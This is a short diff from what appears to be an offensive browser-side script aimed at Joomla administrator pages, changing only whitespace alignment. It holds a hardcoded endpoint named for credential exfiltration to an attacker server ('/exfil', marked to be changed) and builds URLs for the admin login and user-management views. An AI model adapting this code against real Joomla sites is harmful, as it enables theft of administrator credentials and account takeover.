@@ -169,7 +169,7 @@ async function getUri(inputUri) {
 }
 // HARDCODED VALUES
 const attVpsExfilCreds = 'http://192.168.8.24/exfil';   // !!! CHANGE THIS !!!
-const joomlaUriPathWebRoot = '/';                    // !!! CHANGE THIS !!!
+const joomlaUriPathWebRoot = '/';                       // !!! CHANGE THIS !!!
 const joomlaUriPathLogin = joomlaUriPathWebRoot + 'administrator/index.php';
 const joomlaUriPathManageUsers = joomlaUriPathWebRoot + 'administrator/index.php?option=com_users&view=users';
 const joomlaUriLogin = window.location.protocol + '//' + window.location.hostname + joomlaUriPathLogin;
